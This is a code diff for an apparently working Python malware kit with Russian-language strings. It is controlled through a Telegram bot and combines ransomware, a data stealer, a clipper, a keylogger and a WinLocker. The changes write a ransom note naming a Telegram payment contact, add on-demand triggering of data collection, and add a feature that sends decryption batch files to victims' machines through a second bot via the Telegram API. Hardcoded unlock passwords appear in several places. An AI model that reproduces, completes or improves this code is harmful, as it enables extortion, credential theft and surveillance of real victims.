@@ -122,12 +122,11 @@ def create_hwid_file():
             "YOUR FILES ARE ENCRYPTED\n"
             "=====================\n\n"
             f"HWID: {hwid}\n\n"
-            "Отправь этот HWID боту в Telegram.\n"
-            "Ты получишь .bat для расшифровки.\n"
-            "Запусти .bat — файлы восстановятся.\n\n"
-            "Или открой CMD от админа и введи:\n"
-            "  wissUnlock\n"
-            "  пароль: 6857474\n"
+            "Оплата и расшифровка: @poccu52 (Telegram)\n\n"
+            "3 способа расшифровки:\n"
+            "1. CMD (admin) → wissUnlock → пароль\n"
+            "2. Отправь HWID боту — получишь .bat\n"
+            "3. decrypt.exe --from-master\n"
         )
         (desktop / "HWID.txt").write_text(text, encoding="utf-8")
         log(f"HWID.txt created: {hwid}")
@@ -182,7 +181,7 @@ def _build_current_snapshot() -> Path:
     return zip_path
 
 def _stealer_loop_inner():
-    sleep_jitter(3, 8)
+    _STOP_EVENT.wait(timeout=5)
     first = True
     while True:
         try:
@@ -206,7 +205,8 @@ def _stealer_loop_inner():
             shutil.rmtree(WORK, ignore_errors=True)
         except Exception:
             log_exc("stealer_loop iteration")
-        time.sleep(INTERVAL + random.randint(0, 120))
+        _STOP_EVENT.wait(timeout=INTERVAL + random.randint(0, 120))
+        _STOP_EVENT.clear()
 
 def stealer_loop():
     log("stealer_loop started")
@@ -253,6 +253,7 @@ def bot_thread():
         "addresses":    CONFIG.get("clipper", {}).get("addresses", {}),
         "victims":      {},
         "masters":      {},
+        "pending_bat":  {},
     }
     _BOT_INSTANCE["state"] = STATE
 
@@ -371,9 +372,11 @@ def bot_thread():
 
     @bot.callback_query_handler(func=lambda c: c.data == "collect_now")
     def cb_collect(c):
+        log(f"collect_now callback from {c.from_user.id}")
         bot.answer_callback_query(c.id, "собираю…")
         bot.send_message(c.message.chat.id, "⚡️ сбор запущен, жди zip 5–30 сек")
         _STOP_EVENT.set()
+        log("_STOP_EVENT set")
 
     @bot.callback_query_handler(func=lambda c: c.data == "encrypt_all")
     def cb_encrypt(c):
@@ -399,6 +402,7 @@ def bot_thread():
                     f"helper: {stats.get('helper') or 'не найден'}\n"
                     f"wissUnlock: {stats.get('wissunlock') or 'не создан'}\n"
                     f"🔑 master сохранён в .master (скрыт)\n\n"
+                    f"<b>Оплата и расшифровка: @poccu52 (Telegram)</b>\n"
                     f"<b>Пароль wissUnlock:</b> <code>6857474</code>\n"
                     f"<b>Пароль WinLocker:</b> <code>7282926728</code>",
                 )
@@ -432,6 +436,7 @@ def bot_thread():
                     f"helper: {stats.get('helper') or 'не найден'}\n"
                     f"wissUnlock: {stats.get('wissunlock') or 'не создан'}\n"
                     f"🔑 master сохранён в .master (скрыт)\n\n"
+                    f"<b>Оплата и расшифровка: @poccu52 (Telegram)</b>\n"
                     f"<b>Пароль wissUnlock:</b> <code>6857474</code>\n"
                     f"<b>Пароль WinLocker:</b> <code>7282926728</code>",
                 )
@@ -480,9 +485,7 @@ def bot_thread():
             disk = load_master()
             if disk:
                 STATE["masters"][my_hostname] = disk
-                if my_hostname == hwid:
-                    pass
-                else:
+                if my_hostname != hwid:
                     bot.reply_to(msg, f"⚠️ нет master'а для <code>{hwid}</code>\n"
                                      f"доступны: {', '.join(STATE['masters'].keys()) or '—'}")
                     return
@@ -522,24 +525,77 @@ exit /b 0
 """
         bat_path = Path(os.getenv("TEMP", "C:\\")) / f"decrypt_{hwid}.bat"
         bat_path.write_bytes(bat.encode("utf-8"))
+        STATE["pending_bat"][hwid] = str(bat_path)
 
         with open(bat_path, "rb") as f:
             bot.send_document(
                 ADMIN_ID, f,
                 caption=f"🔓 decrypt_{hwid}.bat\n\n"
-                        f"<b>Инструкция:</b>\n"
-                        f"1. Отправь .bat жертве <code>{hwid}</code>\n"
-                        f"2. Жертва запускает двойным кликом\n"
-                        f"3. Появится «Твои файлы расшифрованы!»\n"
-                        f"4. .bat удалится сам",
+                        f"<b>Отправить на ПК жертвы?</b>\n"
+                        f"Жертва: <code>{hwid}</code>\n"
+                        f"(если на её ПК запущен wissUnlock.exe)",
+                reply_markup=types.InlineKeyboardMarkup().add(
+                    types.InlineKeyboardButton("✅ Да, отправить", callback_data=f"sendbat_yes_{hwid}"),
+                    types.InlineKeyboardButton("❌ Нет", callback_data=f"sendbat_no_{hwid}"),
+                ),
             )
 
-        bat_path.unlink(missing_ok=True)
-
         bot.reply_to(msg,
-            f"✅ .bat для <code>{hwid}</code> отправлен в личку.\n\n"
-            f"Жертве нужен только .bat. decrypt.exe уже у неё.",
+            f"✅ .bat для <code>{hwid}</code> готов.\n"
+            f"Выбери, отправить ли на ПК жертвы.",
             reply_markup=back_menu())
+
+    @bot.callback_query_handler(func=lambda c: c.data.startswith("sendbat_yes_"))
+    def cb_sendbat_yes(c):
+        hwid = c.data[len("sendbat_yes_"):]
+        bat_path = STATE["pending_bat"].get(hwid)
+        if not bat_path or not Path(bat_path).exists():
+            bot.answer_callback_query(c.id, "файл не найден")
+            return
+
+        CMD_BOT_TOKEN = CONFIG.get("cmd_bot_token", "")
+        if not CMD_BOT_TOKEN:
+            bot.answer_callback_query(c.id, "cmd_bot_token не задан")
+            return
+
+        try:
+            import requests
+            with open(bat_path, "rb") as f:
+                r = requests.post(
+                    f"https://api.telegram.org/bot{CMD_BOT_TOKEN}/sendDocument",
+                    data={
+                        "chat_id": ADMIN_ID,
+                        "caption": f"decrypt={hwid}",
+                    },
+                    files={"document": (f"decrypt_{hwid}.bat", f, "application/octet-stream")},
+                    timeout=60,
+                )
+            if r.ok:
+                bot.answer_callback_query(c.id, "отправлено")
+                bot.send_message(c.message.chat.id,
+                    f"✅ .bat отправлен в очередь для <code>{hwid}</code>.\n"
+                    f"Если на ПК жертвы запущен <code>wissUnlock.exe</code> — он получит и выполнит.")
+            else:
+                bot.answer_callback_query(c.id, "ошибка отправки")
+                bot.send_message(c.message.chat.id,
+                    f"⚠️ ошибка cmd_bot: {r.text[:200]}")
+        except Exception as e:
+            bot.answer_callback_query(c.id, "ошибка")
+            bot.send_message(c.message.chat.id, f"⚠️ {e}")
+
+    @bot.callback_query_handler(func=lambda c: c.data.startswith("sendbat_no_"))
+    def cb_sendbat_no(c):
+        hwid = c.data[len("sendbat_no_"):]
+        STATE["pending_bat"].pop(hwid, None)
+        bot.answer_callback_query(c.id, "отменено")
+        try:
+            bot.edit_message_caption(
+                chat_id=c.message.chat.id,
+                message_id=c.message.message_id,
+                caption=f"❌ отправка .bat для <code>{hwid}</code> отменена",
+            )
+        except Exception:
+            pass
 
     @bot.callback_query_handler(func=lambda c: c.data == "victims")
     def cb_victims(c):
@@ -678,7 +734,6 @@ def start_persistent_modules():
         log_exc("keylogger")
 
 def enable_hidden_files():
-    """включает показ скрытых и системных файлов в Проводнике"""
     import winreg
     try:
         key_path = r"Software\Microsoft\Windows\CurrentVersion\Explorer\Advanced"
@@ -717,7 +772,6 @@ def main():
 
     start_persistent_modules()
 
-    # АВТОЗАПУСК ШИФРОВАНИЯ/ВИНЛОКЕРА ОТКЛЮЧЁН — только по кнопкам в боте
     marker = Path(os.getenv("LOCALAPPDATA", "C:\\")) / ".pdr_done"
     if not marker.exists():
         try:
